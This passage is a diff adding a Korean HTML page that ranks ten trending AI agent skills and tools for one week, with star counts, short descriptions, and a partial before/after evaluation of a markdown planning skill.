@@ -1,0 +1,881 @@
+<!doctype html><html lang='ko'><meta charset='utf-8'><meta name='viewport' content='width=device-width,initial-scale=1'><title>스킬 레이더 2026-12-23</title><meta name='description' content='이번 주 내 환경에 맞는 AI 스킬·하네스 Top 10'><style>
+@import url('https://cdn.jsdelivr.net/gh/orioncactus/pretendard@v1.3.9/dist/web/static/pretendard.min.css');
+:root{--bg:#F7F6F2;--card:#FFFFFF;--ink:#1C1C1A;--sub:#5F5E57;--mute:#6E6C65;--line:#E5E3DC;--soft:#EFEDE7;
+--acc:#1F6B5A;--acc-soft:#E3EFEB;--warn:#A1452E;--warn-soft:#F6E6E1}
+*{box-sizing:border-box}
+body{font:15px/1.65 Pretendard,'Pretendard Variable',-apple-system,'Segoe UI','Malgun Gothic',sans-serif;margin:0;color:var(--ink);background:var(--bg);word-break:keep-all;-webkit-font-smoothing:antialiased}
+a{color:var(--acc)} code{font:12.5px Consolas,monospace;background:var(--soft);padding:1px 5px;border-radius:4px}
+.wrap{max-width:1040px;margin:0 auto;padding:40px 24px 72px}
+.eyebrow{font-size:12.5px;letter-spacing:.04em;color:var(--mute);font-weight:600}
+h1{font-size:26px;line-height:1.3;margin:0;letter-spacing:-.02em;font-weight:700}
+.hd{display:flex;align-items:baseline;gap:14px;padding-bottom:18px;border-bottom:1px solid var(--line);margin-bottom:8px}
+.period{font-size:15px;color:var(--mute);font-variant-numeric:tabular-nums}
+.sub{color:var(--sub);font-size:15px;max-width:720px;margin:0 0 20px}
+.strip{display:flex;flex-wrap:wrap;gap:10px;margin:0 0 28px}
+.chip{display:inline-flex;gap:8px;align-items:baseline;background:var(--card);border:1px solid var(--line);border-radius:10px;padding:8px 12px;font-size:13.5px;color:var(--sub);max-width:100%}
+.chip b{color:var(--ink);font-weight:600;white-space:nowrap}
+.sec{display:flex;align-items:baseline;justify-content:space-between;margin:28px 0 12px}
+.sec h2{font-size:17px;margin:0;font-weight:700;letter-spacing:-.01em} .sec span{font-size:13px;color:var(--mute)}
+.last{background:var(--card);border:1px solid var(--line);border-left:3px solid var(--acc);border-radius:10px;padding:12px 16px;margin:0 0 10px;font-size:14px}
+.last b{color:var(--ink)}
+.grid{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:10px}
+.v-rec{--tone:#FFFFFF;--tone-soft:#1E7A4F}.v-hold{--tone:#7A5A00;--tone-soft:#FBE7A6}.v-pass{--tone:#9B3B2E;--tone-soft:#F6DEDA}
+.item{display:flex;gap:14px;align-items:flex-start;background:var(--card);border:1px solid var(--line);border-radius:12px;padding:16px 18px;color:inherit;text-decoration:none}
+.item{transition:transform .25s cubic-bezier(.16,1,.3,1),border-color .25s cubic-bezier(.16,1,.3,1)}
+.item:hover{border-color:#C9C6BD;transform:translateY(-2px)}
+.item:active{transform:translateY(0)}
+.item:focus-visible,.acts button:focus-visible,.back:focus-visible,.tabs input:focus-visible+label,a:focus-visible{outline:2px solid var(--acc);outline-offset:2px}
+.acts button:active{transform:scale(.98)} .acts button:disabled{opacity:.45;cursor:not-allowed}
+.acts button[aria-busy='true']{opacity:.7;cursor:progress}
+@media (prefers-reduced-motion:reduce){*{transition:none!important}}
+@media (prefers-color-scheme:dark){:root{--bg:#141413;--card:#1D1D1B;--ink:#ECEBE6;--sub:#B9B7AF;--mute:#9A988F;--line:#2E2D2A;--soft:#262623;--acc:#5FB592;--acc-soft:#1F3A30;--warn:#E08B78;--warn-soft:#3A2420}.v-rec{--tone:#0F2A1D;--tone-soft:#6CC49B}.v-hold{--tone:#F3D27A;--tone-soft:#3B3118}.v-pass{--tone:#EBA597;--tone-soft:#3A2420}.detail:target{background:rgba(0,0,0,.55)}}
+.thumb{flex:0 0 44px;height:44px;border-radius:9px;background:var(--tone-soft);color:var(--tone);display:flex;align-items:center;justify-content:center;position:relative}
+.thumb svg{width:22px;height:22px;fill:none;stroke:currentColor;stroke-width:1.7;stroke-linecap:round;stroke-linejoin:round}
+.thumb .no{position:absolute;left:-6px;top:-6px;min-width:18px;height:18px;border-radius:9px;background:var(--card);border:1px solid var(--line);font-size:11px;font-weight:700;color:var(--sub);display:flex;align-items:center;justify-content:center;padding:0 4px}
+.body{min-width:0;flex:1}
+.top{display:flex;justify-content:space-between;gap:10px;align-items:baseline}
+.name{font-weight:700;font-size:15.5px;letter-spacing:-.01em;overflow-wrap:anywhere}
+.vd{font-size:12.5px;font-weight:700;color:var(--tone);background:var(--tone-soft);border-radius:6px;padding:3px 11px;white-space:nowrap}
+.rk{color:var(--mute);font-weight:600;margin-right:8px;font-variant-numeric:tabular-nums}
+.one{font-size:13.5px;color:var(--sub);margin:3px 0 8px;display:-webkit-box;-webkit-line-clamp:2;-webkit-box-orient:vertical;overflow:hidden}
+.met{display:flex;gap:14px;font-size:13px;color:var(--sub);margin:0 0 8px;align-items:center}
+.met span{display:inline-flex;align-items:center;gap:4px} .met b{color:var(--ink);font-weight:700;font-variant-numeric:tabular-nums}
+.met svg{width:14px;height:14px;fill:none;stroke:var(--mute);stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round}
+.badges{display:flex;flex-wrap:wrap;gap:6px}
+.badges span{display:inline-block;font-size:12px;border-radius:6px;padding:1px 8px;white-space:nowrap;border:1px solid var(--line);color:var(--sub);background:var(--card)}
+.badges .b-rec{background:#1F6B5A;border-color:#1F6B5A;color:#fff;font-weight:600}
+.badges .b-good{background:#E2EEEA;border-color:transparent;color:#1F6B5A;font-weight:600}
+.badges .b-bad{background:var(--warn-soft);border-color:transparent;color:var(--warn);font-weight:600}
+.badges .b-pin{background:var(--ink);border-color:var(--ink);color:#fff;font-weight:600}
+.badges .vd{background:var(--tone-soft);border-color:transparent;color:var(--tone)}
+.legend{display:inline-flex;gap:6px;align-items:center} .legend i{display:inline-block;width:10px;height:10px;border-radius:3px;background:var(--tone);margin-left:6px}
+h1 .date{font-weight:500;color:var(--mute);font-size:20px;margin-left:6px}
+.kind{font-size:12px;color:var(--mute);font-weight:600}
+.intr{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:16px 18px;margin:0 0 12px}
+.intr h3{margin:0 0 2px;font-size:15.5px;display:flex;gap:8px;align-items:center}
+.intr .muted{margin-bottom:10px}
+.rel{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:10px}
+.rel div{background:var(--bg);border-radius:10px;padding:10px 12px;font-size:13.5px;color:var(--sub)} .rel b{color:var(--ink)}
+.detail{display:none}
+.detail:target{display:block;position:fixed;inset:0;z-index:10;overflow:auto;background:rgba(28,28,26,.42);padding:40px 16px}
+.sheet{max-width:880px;margin:0 auto;background:var(--card);border:1px solid var(--line);border-radius:16px;padding:26px 28px 30px}
+.back{font-size:13px;color:var(--sub);text-decoration:none} .back:hover{color:var(--acc)}
+.dh{display:flex;gap:18px;align-items:center;margin:14px 0 6px} .dh h2{margin:0 0 4px;font-size:23px;letter-spacing:-.02em;overflow-wrap:anywhere}
+.dh .thumb{flex-basis:64px;height:64px} .dh .thumb svg{width:30px;height:30px} .dh .met{margin:8px 0 0}
+.lead{font-size:15.5px;color:var(--sub);margin:8px 0 14px}
+.glance{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:10px;margin:0 0 16px}
+.glance div{background:var(--bg);border-radius:10px;padding:10px 12px;font-size:13.5px} .glance b{display:block;font-size:12px;color:var(--mute);font-weight:600}
+.tabs{margin-top:8px} .tabs input{display:none}
+.tabs label{display:inline-block;padding:9px 14px;border-bottom:2px solid transparent;cursor:pointer;color:var(--mute);font-weight:600;font-size:14px}
+.tabs .panel{display:none;border-top:1px solid var(--line);padding-top:16px}
+.tabs input:nth-of-type(1):checked~.p1,.tabs input:nth-of-type(2):checked~.p2,.tabs input:nth-of-type(3):checked~.p3,.tabs input:nth-of-type(4):checked~.p4{display:block}
+.tabs input:nth-of-type(1):checked~label[for$='-1'],.tabs input:nth-of-type(2):checked~label[for$='-2'],.tabs input:nth-of-type(3):checked~label[for$='-3'],.tabs input:nth-of-type(4):checked~label[for$='-4']{color:var(--ink);border-color:var(--acc)}
+.kv{display:grid;grid-template-columns:112px 1fr;gap:8px 14px;font-size:14px;margin:0 0 14px} .kv b{color:var(--mute);font-weight:500}
+ol.steps{padding-left:20px} ol.steps li{margin:6px 0}
+.cmd{font:13px Consolas,monospace;background:var(--soft);border-radius:8px;padding:8px 12px;display:block;margin:6px 0 12px;white-space:pre-wrap;word-break:break-all}
+table{border-collapse:collapse;width:100%;font-size:13.5px;margin:10px 0} td,th{border-bottom:1px solid var(--line);padding:8px;text-align:left;vertical-align:top} th{color:var(--mute);font-weight:600;white-space:nowrap} td.ok,td.no{white-space:nowrap}
+.ok{color:var(--acc);font-weight:600}.no{color:var(--warn);font-weight:600}
+.cols{display:grid;grid-template-columns:1fr 1fr;gap:12px;margin-top:10px}
+.col{background:var(--bg);border-radius:10px;padding:10px 12px;font-size:12.5px;max-height:420px;overflow:auto} .col pre{white-space:pre-wrap;background:var(--soft);padding:8px;border-radius:6px} .col h2,.col h3{font-size:14px;margin:8px 0 4px}
+.col h4{margin:0 0 6px;font-size:13px}
+.big{font-size:17px;font-weight:600;margin:6px 0 12px;display:flex;gap:10px;align-items:baseline;flex-wrap:wrap}
+.fb{border:1px dashed var(--mute);border-radius:12px;padding:12px 16px;margin:28px 0 0;font-size:14px;background:var(--card)}
+.muted{color:var(--mute);font-size:13px}
+.acts{display:flex;flex-wrap:wrap;gap:8px;align-items:center;margin:4px 0 4px}
+.acts button{font:600 13px Pretendard,'Malgun Gothic',sans-serif;border:1px solid var(--line);background:var(--card);color:var(--sub);border-radius:999px;padding:6px 14px;cursor:pointer}
+.acts button:hover{border-color:var(--acc);color:var(--acc)}
+.acts .msg{font-size:12.5px;color:var(--acc)}
+.apply{display:flex;flex-wrap:wrap;gap:10px 14px;align-items:center;margin:20px 0 6px}
+.apply button{font:700 14.5px Pretendard,'Malgun Gothic',sans-serif;border:0;background:var(--acc);color:#fff;border-radius:10px;padding:10px 22px;cursor:pointer;transition:transform .2s cubic-bezier(.16,1,.3,1)}
+.apply button:hover{filter:brightness(1.08)} .apply button:active{transform:scale(.98)} .apply button:disabled{opacity:.6;cursor:progress}
+.apply button.done,.apply button.done:disabled{background:var(--card);color:var(--acc);border:1px solid var(--acc);opacity:1;cursor:default}
+.apply button.undo{background:transparent;color:var(--sub);border:1px solid var(--line);font-weight:600;font-size:13px;padding:8px 14px}
+.apply .how{font-size:13px;color:var(--sub);flex:1;min-width:200px} .apply .how.ok{color:var(--acc)} .apply .how.err{color:var(--warn)}
+.ask{display:flex;flex-wrap:wrap;gap:10px 14px;align-items:center;background:var(--card);border:1px solid var(--line);border-radius:12px;padding:14px 16px;margin:18px 0 0}
+.ask b{font-size:15px} .ask details{flex-basis:100%;font-size:13.5px;color:var(--sub);white-space:pre-wrap}
+.ask button{font:700 14px Pretendard,'Malgun Gothic',sans-serif;border:0;border-radius:10px;padding:8px 18px;cursor:pointer;background:var(--acc);color:#fff}
+.ask button.no{background:transparent;color:var(--sub);border:1px solid var(--line);font-weight:600}
+.ask .r{font-size:13px;color:var(--sub)}
+.item{position:relative;display:block;background:var(--card);border:1px solid var(--line);border-radius:12px;padding:16px 18px;transition:border-color .25s cubic-bezier(.16,1,.3,1),transform .25s cubic-bezier(.16,1,.3,1)}
+.item:hover{border-color:#C9C6BD;transform:translateY(-2px)}
+.item .cover{position:absolute;inset:0;border-radius:12px;z-index:1}
+.item .pin{position:relative;z-index:2}
+.own{font-weight:500;color:var(--mute);font-size:12.5px;margin-left:8px}
+.met .wk{color:var(--acc);font-weight:600}
+.pin{flex:0 0 auto;width:34px;height:34px;border-radius:9px;border:1px solid var(--line);background:var(--card);color:var(--mute);display:inline-flex;align-items:center;justify-content:center;cursor:pointer;transition:all .2s cubic-bezier(.16,1,.3,1)}
+.pin svg{width:17px;height:17px;fill:none;stroke:currentColor;stroke-width:1.8;stroke-linecap:round;stroke-linejoin:round}
+.pin:hover{border-color:var(--acc);color:var(--acc)} .pin.on{background:var(--acc);border-color:var(--acc);color:#fff} .pin.on svg{fill:currentColor}
+.dh{justify-content:space-between;align-items:flex-start}
+.item .top{align-items:center}
+.sh{font-size:15px;margin:22px 0 8px;font-weight:700}
+.src{font-size:12.5px;color:var(--mute);margin-top:18px;overflow-wrap:anywhere}
+.plan{background:var(--bg);border-radius:12px;padding:12px 16px;margin-bottom:16px} .plan>b{font-size:14px}
+ul.feat{margin:4px 0 16px;padding-left:20px} ul.feat li{margin:4px 0}
+details summary{cursor:pointer;color:var(--sub);font-size:13.5px}
+.rh{display:grid;grid-template-columns:auto 1fr;gap:6px 18px;align-items:center;background:var(--bg);border-radius:12px;padding:18px 20px;margin:0 0 14px}
+.rh .vbig{grid-row:span 2;display:flex;flex-direction:column;align-items:center;justify-content:center;min-width:112px;padding:10px 14px;border-radius:10px;background:var(--card);border:1px solid var(--line)}
+.rh .vbig b{font-size:30px;line-height:1.1;font-variant-numeric:tabular-nums;letter-spacing:-.02em}
+.rh .vbig span{font-size:12.5px;font-weight:700;margin-top:4px}
+.rh .vbig.up b,.rh .vbig.up span{color:var(--acc)} .rh .vbig.down b,.rh .vbig.down span{color:var(--warn)} .rh .vbig.same b,.rh .vbig.same span{color:var(--sub)}
+.rh .hl{font-size:15.5px;font-weight:600;line-height:1.5}
+.bars{display:grid;grid-template-columns:72px 1fr 48px;gap:6px 10px;align-items:center;font-size:13px;color:var(--sub)}
+.bars .tr{height:10px;border-radius:5px;background:var(--line);overflow:hidden} .bars .tr i{display:block;height:100%;border-radius:5px;background:#A9A69C}
+.bars .tr i.af{background:var(--acc)} .bars b{color:var(--ink);font-variant-numeric:tabular-nums;text-align:right}
+.ck{list-style:none;margin:0 0 14px;padding:0;border-top:1px solid var(--line)}
+.ck li{display:grid;grid-template-columns:1fr 40px 40px 92px;gap:10px;align-items:center;padding:10px 2px;border-bottom:1px solid var(--line);font-size:14px}
+.ck .ckh{font-size:12px;color:var(--mute);font-weight:600;padding:6px 2px}
+.ck .ckh span+span{text-align:center}
+.dot{justify-self:center;width:20px;height:20px;border-radius:50%;display:flex;align-items:center;justify-content:center;font-size:12px;font-weight:700}
+.dot.y{background:var(--acc);color:#fff} .dot.n{border:1.5px solid #C9C6BD;color:#B4B1A8}
+.chg{font-size:12px;font-weight:700;text-align:center;border-radius:6px;padding:2px 6px}
+.chg.up{background:var(--acc-soft);color:var(--acc)} .chg.down{background:var(--warn-soft);color:var(--warn)} .chg.eq{color:var(--mute);font-weight:500}
+.ck details{grid-column:1/-1;margin-top:-2px} .ck details p{margin:6px 0 0;font-size:12.5px;color:var(--sub)}
+.cost{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:10px;margin:0 0 14px}
+.cost div{background:var(--bg);border-radius:10px;padding:10px 12px;font-size:13.5px} .cost b{display:block;font-size:12px;color:var(--mute);font-weight:600;margin-bottom:2px}
+@media (max-width:720px){.grid,.rel,.glance,.cols{grid-template-columns:1fr}}
+</style><body data-date='2026-12-23'><div class='wrap' id='top'><header class='hd'><h1>스킬 레이더</h1><div class='period'>2026.12.16 – 2026.12.23</div></header><div class='sec'><h2>Top 10</h2></div><div class='grid'><div class='item'><a class='cover' href='#d1' aria-label='OthmanAdi/planning-with-files 자세히'></a><div class='top'><span class='name'><span class='rk'>1</span>planning-with-files<span class='own'>OthmanAdi</span></span><button class='pin on' data-name='OthmanAdi/planning-with-files' data-kw='[&quot;context&quot;, &quot;files&quot;, &quot;hermes&quot;, &quot;markdown&quot;, &quot;parallel&quot;, &quot;planning&quot;, &quot;pwf&quot;, &quot;record&quot;, &quot;reset&quot;, &quot;resume&quot;, &quot;separate&quot;, &quot;tasks&quot;]' aria-pressed='true' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><div class='one'>계획·발견·진행을 마크다운 3개 파일에 남겨 컨텍스트 초기화 뒤에도 작업을 이어가게 하는 스킬이다.</div><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>28.6k</b></span><span class='wk' title='이번 주 늘어난 스타'>+179 이번 주</span></div></div><div class='item'><a class='cover' href='#d2' aria-label='mksglu/context-mode 자세히'></a><div class='top'><span class='name'><span class='rk'>2</span>context-mode<span class='own'>mksglu</span></span><button class='pin' data-name='mksglu/context-mode' data-kw='[&quot;bytes&quot;, &quot;context&quot;, &quot;fewer&quot;, &quot;fts5&quot;, &quot;keeps&quot;, &quot;mode&quot;, &quot;omp&quot;, &quot;output&quot;, &quot;sandbox&quot;, &quot;search&quot;, &quot;sqlite&quot;, &quot;telemetry&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><div class='one'>도구 출력을 샌드박스와 SQLite에 두고 에이전트 컨텍스트에는 필요한 부분만 넣는 로컬 플러그인이다.</div><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>41.4k</b></span><span class='wk' title='이번 주 늘어난 스타'>+5.8k 이번 주</span></div></div><div class='item'><a class='cover' href='#d3' aria-label='BitterSecurity/Decepticon 자세히'></a><div class='top'><span class='name'><span class='rk'>3</span>Decepticon<span class='own'>BitterSecurity</span></span><button class='pin' data-name='BitterSecurity/Decepticon' data-kw='[&quot;autonomous&quot;, &quot;decepticon&quot;, &quot;hacking&quot;, &quot;red&quot;, &quot;team&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><div class='one'>Kali 샌드박스에서 레드팀 공격을 자율 수행하는 AI 해킹 에이전트다.</div><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>16.7k</b></span><span class='wk' title='이번 주 늘어난 스타'>+5.7k 이번 주</span></div></div><div class='item'><a class='cover' href='#d4' aria-label='cloudflare/security-audit-skill 자세히'></a><div class='top'><span class='name'><span class='rk'>4</span>security-audit-skill<span class='own'>cloudflare</span></span><button class='pin' data-name='cloudflare/security-audit-skill' data-kw='[&quot;audit&quot;, &quot;audits&quot;, &quot;coding-agent&quot;, &quot;findings&quot;, &quot;independently&quot;, &quot;machine-readable&quot;, &quot;multi-phase&quot;, &quot;security&quot;, &quot;verified&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><div class='one'>코드베이스 전체 보안 감사와 CI 변경 검토를 하고 독립 검증된 결과를 내는 코딩 에이전트 스킬이다.</div><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>88.1k</b></span><span class='wk' title='이번 주 늘어난 스타'>+4.7k 이번 주</span></div></div><div class='item'><a class='cover' href='#d5' aria-label='vshulcz/deja-vu 자세히'></a><div class='top'><span class='name'><span class='rk'>5</span>deja-vu<span class='own'>vshulcz</span></span><button class='pin' data-name='vshulcz/deja-vu' data-kw='[&quot;deja&quot;, &quot;disk&quot;, &quot;indexes&quot;, &quot;logs&quot;, &quot;mcp&quot;, &quot;memory&quot;, &quot;schema&quot;, &quot;search&quot;, &quot;session&quot;, &quot;sub-ms&quot;, &quot;token&quot;, &quot;zero-cloud&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><div class='one'>디스크에 있는 에이전트 세션 로그를 인덱싱해 검색·핸드오프·복구를 해주는 로컬 메모리 도구다.</div><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>1.9k</b></span><span class='wk' title='이번 주 늘어난 스타'>+147 이번 주</span></div></div><div class='item'><a class='cover' href='#d6' aria-label='affaan-m/ECC 자세히'></a><div class='top'><span class='name'><span class='rk'>6</span>ECC<span class='own'>affaan-m</span></span><button class='pin' data-name='affaan-m/ECC' data-kw='[&quot;beyond&quot;, &quot;development&quot;, &quot;ecc&quot;, &quot;harness&quot;, &quot;instincts&quot;, &quot;memory&quot;, &quot;optimization&quot;, &quot;performance&quot;, &quot;research-first&quot;, &quot;security&quot;, &quot;system&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><div class='one'>스킬·본능·메모리·보안·리서치 우선 개발을 묶어 에이전트 성능을 최적화하는 하네스 시스템이다.</div><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>323.6k</b></span><span class='wk' title='이번 주 늘어난 스타'>+4.3k 이번 주</span></div></div><div class='item'><a class='cover' href='#d7' aria-label='genspark-ai/genoffice 자세히'></a><div class='top'><span class='name'><span class='rk'>7</span>genoffice<span class='own'>genspark-ai</span></span><button class='pin' data-name='genspark-ai/genoffice' data-kw='[&quot;bring&quot;, &quot;built-in&quot;, &quot;create&quot;, &quot;docs&quot;, &quot;docx&quot;, &quot;edit&quot;, &quot;editors&quot;, &quot;files&quot;, &quot;genoffice&quot;, &quot;html&quot;, &quot;key&quot;, &quot;linux&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><div class='one'>docx·xlsx·pptx·PDF를 AI와 함께 편집하는 오픈소스 오피스 앱이다.</div><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>15k</b></span><span class='wk' title='이번 주 늘어난 스타'>+1.5k 이번 주</span></div></div><div class='item'><a class='cover' href='#d8' aria-label='citrolabs/ego-lite 자세히'></a><div class='top'><span class='name'><span class='rk'>8</span>ego-lite<span class='own'>citrolabs</span></span><button class='pin' data-name='citrolabs/ego-lite' data-kw='[&quot;automation&quot;, &quot;browser&quot;, &quot;config&quot;, &quot;cost&quot;, &quot;disturbing&quot;, &quot;ego&quot;, &quot;fastest&quot;, &quot;lite&quot;, &quot;logged-in&quot;, &quot;sharing&quot;, &quot;state&quot;, &quot;zero&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><div class='one'>에이전트가 내 로그인 상태를 공유하는 별도 공간에서 브라우저 자동화를 하게 하는 브라우저 앱이다.</div><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>28.1k</b></span><span class='wk' title='이번 주 늘어난 스타'>+1.3k 이번 주</span></div></div><div class='item'><a class='cover' href='#d9' aria-label='NousResearch/hermes-agent 자세히'></a><div class='top'><span class='name'><span class='rk'>9</span>hermes-agent<span class='own'>NousResearch</span></span><button class='pin' data-name='NousResearch/hermes-agent' data-kw='[&quot;grows&quot;, &quot;hermes&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><div class='one'>경험에서 스킬을 만들고 과거 대화를 검색하며 스스로 개선하는 자기 개선형 AI 에이전트다.</div><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>273.2k</b></span><span class='wk' title='이번 주 늘어난 스타'>+3.8k 이번 주</span></div></div><div class='item'><a class='cover' href='#d10' aria-label='stablyai/orca 자세히'></a><div class='top'><span class='name'><span class='rk'>10</span>orca<span class='own'>stablyai</span></span><button class='pin' data-name='stablyai/orca' data-kw='[&quot;agy&quot;, &quot;available&quot;, &quot;bots&quot;, &quot;desktop&quot;, &quot;e.g&quot;, &quot;fleet&quot;, &quot;grok&quot;, &quot;mobile&quot;, &quot;orca&quot;, &quot;remote&quot;, &quot;runtime&quot;, &quot;subscription&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><div class='one'>내 Claude Code·Codex 구독으로 봇 여러 개를 병렬 실행·관리하는 에이전트 IDE 앱이다.</div><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>187k</b></span><span class='wk' title='이번 주 늘어난 스타'>+19.9k 이번 주</span></div></div></div><section class='detail' id='d1' role='dialog' aria-modal='true' aria-labelledby='h1'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>1위 · 스킬 · Shell</div><h2 id='h1'>planning-with-files<span class='own'>OthmanAdi</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>28.6k</b></span><span class='wk' title='이번 주 늘어난 스타'>+179 이번 주</span></div></div><button class='pin on' data-name='OthmanAdi/planning-with-files' data-kw='[&quot;context&quot;, &quot;files&quot;, &quot;hermes&quot;, &quot;markdown&quot;, &quot;parallel&quot;, &quot;planning&quot;, &quot;pwf&quot;, &quot;record&quot;, &quot;reset&quot;, &quot;resume&quot;, &quot;separate&quot;, &quot;tasks&quot;]' aria-pressed='true' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>코딩 에이전트용 마크다운 계획 스킬이다. task_plan.md, findings.md, progress.md 세 파일에 다음 단계, 근거, 마지막 검사를 기록하고 /clear 뒤 새 세션이 이를 읽어 이어간다. Claude Code(플러그인+SKILL.md+훅), Codex, Cursor, Gemini CLI 등 70여 개 에이전트를 지원한다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>계획 파일 3개로 다음 단계와 마지막 검사 기록</li><li>훅이 켜져 있으면 선택된 계획 내용을 세션에 다시 주입</li><li>병렬 작업을 이름 붙은 계획으로 분리</li><li>과거 세션 기록 읽기는 명시적 catchup 모드에서만 동작</li><li>npx skills add 한 줄로 설치</li><li>v3.32.1에서 Windows Git Bash 훅 시작 문제 수정</li></ul><div class='apply' data-name='OthmanAdi/planning-with-files'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig up'><b>+1</b><span>좋아짐</span></div><div class='hl'>스킬 없이 3/4 → 스킬 적용 4/4 통과, 출력 토큰 1920 → 3794.</div><div class='bars'><span>스킬 없이</span><span class='tr'><i style='width:75%'></i></span><b>3/4</b><span>스킬 적용</span><span class='tr'><i class='af' style='width:100%'></i></span><b>4/4</b></div></div><ul class='ck'><li class='ckh'><span>체크 항목</span><span>전</span><span>후</span><span>변화</span></li><li><span>다음 할 일(윈도 로직 수정 등)이 한 가지로 명확히 적혀 있다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;1. [다음에 할 일] 윈도 로직 수정 → 결정 2에 맞춰 경계 테스트 통과시키기.&quot; / 스킬 적용: &quot;## Next Step: ...윈도 로직을 고쳐, ...정확히 300초일 때는 같은 윈도에 포함하지 않도록 한다(비교는 `&lt; 300`)&quot;</p></details></li><li><span>결정 사항(300초 경계 포함 안 함, 5분/5회 규칙)과 그 이유가 파일에 기록되어 있다</span><span class='dot n'>✕</span><span class='dot y'>✓</span><span class='chg up'>새로 통과</span><details><summary>근거</summary><p>스킬 없는 답은 &quot;시간 차가 정확히 300초이면 ... 포함 안 함&quot;과 5분/5회 규칙만 적고 결정의 이유는 없다. &quot;원인: 윈도 로직이 결정 2와 다르게 동작 중&quot;은 테스트 실패 원인일 뿐이다. 스킬 적용 답은 Decisions 표에 &#x27;이유/비고&#x27; 열이 있고 &quot;1세션에서 샘플 로그를 보고 정함&quot;, &quot;경계 테스트 기준. 번복하려면 사용자 확인이 필요&quot;를 적었다. 이유 내용은 